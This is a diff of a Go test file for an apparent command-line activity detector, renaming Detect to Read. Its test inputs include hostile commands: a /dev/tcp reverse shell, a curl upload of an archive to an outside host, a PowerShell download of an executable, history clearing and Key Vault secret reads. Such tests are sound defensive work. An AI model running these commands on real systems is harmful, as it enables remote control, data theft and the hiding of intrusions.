@@ -18,7 +18,7 @@ func names(hits []Hit) []string {
 	return out
 }
 
-func TestDetect(t *testing.T) {
+func TestRead(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -81,14 +81,14 @@ func TestDetect(t *testing.T) {
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			if got := names(table.Detect(tt.line)); !slices.Equal(got, tt.want) {
-				t.Errorf("Detect(%q) = %q, want %q", tt.line, got, tt.want)
+			if got := names(table.Read(tt.line)); !slices.Equal(got, tt.want) {
+				t.Errorf("Read(%q) = %q, want %q", tt.line, got, tt.want)
 			}
 		})
 	}
 }
 
-func TestDetectWindows(t *testing.T) {
+func TestReadWindows(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -142,8 +142,8 @@ func TestDetectWindows(t *testing.T) {
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			if got := names(table.Detect(tt.line)); !slices.Equal(got, tt.want) {
-				t.Errorf("Detect(%q) = %q, want %q", tt.line, got, tt.want)
+			if got := names(table.Read(tt.line)); !slices.Equal(got, tt.want) {
+				t.Errorf("Read(%q) = %q, want %q", tt.line, got, tt.want)
 			}
 		})
 	}
@@ -299,21 +299,21 @@ var linuxCases = []struct {
 	{`unzip out.zip`, nil},
 }
 
-func TestDetectLinux(t *testing.T) {
+func TestReadLinux(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
 	}
 	for _, tt := range linuxCases {
 		t.Run(tt.line, func(t *testing.T) {
-			if got := names(table.Detect(tt.line)); !slices.Equal(got, tt.want) {
-				t.Errorf("Detect(%q) = %q, want %q", tt.line, got, tt.want)
+			if got := names(table.Read(tt.line)); !slices.Equal(got, tt.want) {
+				t.Errorf("Read(%q) = %q, want %q", tt.line, got, tt.want)
 			}
 		})
 	}
 }
 
-func TestDetectCountsLinesOnce(t *testing.T) {
+func TestReadCountsLinesOnce(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -324,7 +324,7 @@ func TestDetectCountsLinesOnce(t *testing.T) {
 		"echo done",
 		"Get-AzKeyVaultSecret -VaultName b",
 	}, "\r\n")
-	hits := table.Detect(text)
+	hits := table.Read(text)
 	if len(hits) != 1 || hits[0].Name != "KeyVaultSecretRead" || hits[0].Lines != 3 || hits[0].LastLine != 4 {
 		t.Errorf("hits = %+v, want KeyVaultSecretRead on 3 lines, the last of them line 4", hits)
 	}
@@ -333,16 +333,16 @@ func TestDetectCountsLinesOnce(t *testing.T) {
 	}
 }
 
-func TestDetectKeepsTableOrder(t *testing.T) {
+func TestReadKeepsTableOrder(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
 	}
 	text := "az keyvault list\nAdd-MgApplicationPassword -ApplicationId $a\n"
-	if got, want := names(table.Detect(text)), []string{"AppCredentialAddition", "AzureResourceEnumeration"}; !slices.Equal(got, want) {
-		t.Errorf("Detect = %q, want %q", got, want)
+	if got, want := names(table.Read(text)), []string{"AppCredentialAddition", "AzureResourceEnumeration"}; !slices.Equal(got, want) {
+		t.Errorf("Read = %q, want %q", got, want)
 	}
-	hits := table.Detect(text)
+	hits := table.Read(text)
 	if !slices.Equal(hits[0].Attack, []string{"T1098.001"}) || !slices.Equal(hits[1].Attack, []string{"T1580", "T1526"}) {
 		t.Errorf("techniques = %q and %q, want those of the data file", hits[0].Attack, hits[1].Attack)
 	}
@@ -356,8 +356,8 @@ func TestDetectKeepsTableOrder(t *testing.T) {
 	if visited != len(table.Names()) {
 		t.Errorf("Each visited %d activities of %d", visited, len(table.Names()))
 	}
-	if got := table.Detect(""); got != nil {
-		t.Errorf("Detect of nothing = %+v, want none", got)
+	if got := table.Read(""); got != nil {
+		t.Errorf("Read of nothing = %+v, want none", got)
 	}
 }
 
@@ -379,7 +379,7 @@ func TestTactics(t *testing.T) {
 	}
 }
 
-func TestDetectInContext(t *testing.T) {
+func TestReadInContext(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -443,8 +443,8 @@ func TestDetectInContext(t *testing.T) {
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
-			if got := names(table.Detect(tt.text)); !slices.Equal(got, tt.want) {
-				t.Errorf("Detect(%q) = %q, want %q", tt.text, got, tt.want)
+			if got := names(table.Read(tt.text)); !slices.Equal(got, tt.want) {
+				t.Errorf("Read(%q) = %q, want %q", tt.text, got, tt.want)
 			}
 		})
 	}
@@ -640,15 +640,15 @@ var shareCases = []struct {
 
 // A command that lists the shares of a host, opens one, copies from it or
 // to it, or closes it shows what it does; a copy on one machine shows nothing.
-func TestDetectShares(t *testing.T) {
+func TestReadShares(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
 	}
 	for _, tt := range shareCases {
 		t.Run(tt.line, func(t *testing.T) {
-			if got := names(table.Detect(tt.line)); !slices.Equal(got, tt.want) {
-				t.Errorf("Detect(%q) = %q, want %q", tt.line, got, tt.want)
+			if got := names(table.Read(tt.line)); !slices.Equal(got, tt.want) {
+				t.Errorf("Read(%q) = %q, want %q", tt.line, got, tt.want)
 			}
 		})
 	}
@@ -732,9 +732,9 @@ func TestArchiveSubjects(t *testing.T) {
 		`shutil.make_archive("/tmp/out", "zip", "/srv")`:                   "/tmp/out",
 		`tarfile.open("out.tar.bz2", "w:bz2")`:                             "out.tar.bz2",
 	} {
-		hits := table.Detect(line)
+		hits := table.Read(line)
 		if len(hits) != 1 || hits[0].Name != "ArchiveCreation" || len(hits[0].Evidence) != 1 {
-			t.Errorf("Detect(%q) = %q, want ArchiveCreation alone on one line", line, names(hits))
+			t.Errorf("Read(%q) = %q, want ArchiveCreation alone on one line", line, names(hits))
 			continue
 		}
 		var got []string
@@ -744,7 +744,7 @@ func TestArchiveSubjects(t *testing.T) {
 			}
 		}
 		if !slices.Equal(got, []string{want}) {
-			t.Errorf("Detect(%q) names the archives %q, want %q", line, got, want)
+			t.Errorf("Read(%q) names the archives %q, want %q", line, got, want)
 		}
 	}
 }
@@ -782,7 +782,7 @@ func TestShown(t *testing.T) {
 	if err != nil {
 		t.Fatalf("a table with an actor: %v", err)
 	}
-	if e := actor.Detect("abc")[0].Evidence[0]; !slices.Equal(e.Subjects, []Subject{{"task", "abc"}}) || !slices.Equal(e.By, []Subject{{"runs", "abc"}}) {
+	if e := actor.Read("abc")[0].Evidence[0]; !slices.Equal(e.Subjects, []Subject{{"task", "abc"}}) || !slices.Equal(e.By, []Subject{{"runs", "abc"}}) {
 		t.Errorf("an actor's subject: subjects %q by %q, want it by itself", e.Subjects, e.By)
 	}
 	for name, labels := range map[string]string{
@@ -860,7 +860,7 @@ func untried(t Table) Table {
 
 // Trying a pattern only on the lines that hold its texts finds what trying
 // it on every line finds, in a small text, a large one and one that folds.
-func TestDetectByLiteralEqualsEveryLine(t *testing.T) {
+func TestReadByLiteralEqualsEveryLine(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -877,7 +877,7 @@ func TestDetectByLiteralEqualsEveryLine(t *testing.T) {
 		{"a path configuration file", "usr/lib/python3/dist-packages/x.pth", lines},
 	} {
 		t.Run(tt.name, func(t *testing.T) {
-			got, want := table.DetectFile(tt.path, tt.text), plain.DetectFile(tt.path, tt.text)
+			got, want := table.ReadFile(tt.path, tt.text), plain.ReadFile(tt.path, tt.text)
 			if len(want) < 20 {
 				t.Fatalf("every line shows %d activities: the text does not try the literals", len(want))
 			}
@@ -888,18 +888,18 @@ func TestDetectByLiteralEqualsEveryLine(t *testing.T) {
 	}
 }
 
-func TestDetectWithoutLiterals(t *testing.T) {
+func TestReadWithoutLiterals(t *testing.T) {
 	table, err := decode([]byte(`{"contexts":{"numbered":"^[0-9]+ "},"activities":[
 		{"name":"Versioned","tactics":["T"],"attack":["X"],"patterns":["\\d+\\.\\d+\\.\\d+"],"unless":"skip"},
 		{"name":"Dated","tactics":["T"],"attack":["X"],"context":"numbered","paths":["\\d{4}-\\d{2}"]}]}`))
 	if err != nil {
 		t.Fatal(err)
 	}
-	hits := table.Detect("1 release 1.2.3\n\nskip 4.5.6\n7.8.9 and 2026-10\nplain\n")
+	hits := table.Read("1 release 1.2.3\n\nskip 4.5.6\n7.8.9 and 2026-10\nplain\n")
 	if len(hits) != 2 || hits[0].Name != "Versioned" || hits[0].Lines != 2 || hits[1].Name != "Dated" || hits[1].Lines != 1 {
 		t.Errorf("hits = %+v, want Versioned on 2 lines and Dated on 1", hits)
 	}
-	if hits := table.Detect("release 1.2.3 on 2026-10\n"); len(hits) != 1 {
+	if hits := table.Read("release 1.2.3 on 2026-10\n"); len(hits) != 1 {
 		t.Errorf("hits = %+v, want Versioned alone outside the context", hits)
 	}
 }
@@ -915,7 +915,7 @@ func subjectsOf(hits []Hit, name string) []Subject {
 }
 
 // An activity says what it acted on: the account, the file, the host.
-func TestDetectSubjects(t *testing.T) {
+func TestReadSubjects(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
@@ -962,7 +962,7 @@ func TestDetectSubjects(t *testing.T) {
 	}
 	for _, tt := range tests {
 		t.Run(tt.text, func(t *testing.T) {
-			if got := subjectsOf(table.Detect(tt.text), tt.activity); !slices.Equal(got, tt.want) {
+			if got := subjectsOf(table.Read(tt.text), tt.activity); !slices.Equal(got, tt.want) {
 				t.Errorf("subjects of %s = %v, want %v", tt.activity, got, tt.want)
 			}
 		})
@@ -976,7 +976,7 @@ func TestSubjectPlain(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	held := subjectsOf(table.Detect("H=203.0.113.41\nexec 3<>/dev/tcp/$H/$PORT"), "ReverseShell")
+	held := subjectsOf(table.Read("H=203.0.113.41\nexec 3<>/dev/tcp/$H/$PORT"), "ReverseShell")
 	if len(held) != 2 || held[0].Plain() != "203.0.113.41" || held[1].Plain() != "$PORT" {
 		t.Errorf("the subjects %v are plain %q, want the value of $H and $PORT as it stands", held, []string{held[0].Plain(), held[1].Plain()})
 	}
@@ -992,13 +992,13 @@ func TestSubjectPlain(t *testing.T) {
 
 // Evidence names the line as it stands in the file, even after a command
 // that is continued over lines, and keeps a bounded number of bounded lines.
-func TestDetectEvidence(t *testing.T) {
+func TestReadEvidence(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
 		t.Fatal(err)
 	}
 	text := "#!/bin/bash\ncurl -s \\\n  -T out.tgz \\\n  https://files.example.net/up\n\n   history   -c  \n"
-	hits := table.Detect(text)
+	hits := table.Read(text)
 	if got := names(hits); !slices.Equal(got, []string{"FileUpload", "HistoryClearing"}) {
 		t.Fatalf("activities = %q", got)
 	}
@@ -1008,14 +1008,14 @@ func TestDetectEvidence(t *testing.T) {
 	if e := hits[1].Evidence; len(e) != 1 || e[0].Line != 6 || e[0].Last != 0 || e[0].Text != "history -c" {
 		t.Errorf("a line after a continued command: evidence = %+v, want line 6 alone", e)
 	}
-	if e := table.Detect("Invoke-WebRequest `\r\n  -Uri http://203.0.113.10/a.exe `\r\n  -OutFile a.exe\r\n")[0].Evidence; len(e) != 1 || e[0].Line != 1 || e[0].Last != 3 {
+	if e := table.Read("Invoke-WebRequest `\r\n  -Uri http://203.0.113.10/a.exe `\r\n  -OutFile a.exe\r\n")[0].Evidence; len(e) != 1 || e[0].Line != 1 || e[0].Last != 3 {
 		t.Errorf("a command of PowerShell continued over lines: evidence = %+v, want lines 1 to 3", e)
 	}
 	var many strings.Builder
 	for range maxEvidence + 5 {
 		many.WriteString("history -c # " + strings.Repeat("é", maxText) + "\n")
 	}
-	hits = table.Detect(many.String())
+	hits = table.Read(many.String())
 	if len(hits) != 1 || hits[0].Lines != maxEvidence+5 || len(hits[0].Evidence) != maxEvidence || hits[0].LastLine != maxEvidence+5 {
 		t.Fatalf("many lines: %d lines counted to line %d and %d kept, want %d and %d", hits[0].Lines, hits[0].LastLine, len(hits[0].Evidence), maxEvidence+5, maxEvidence)
 	}
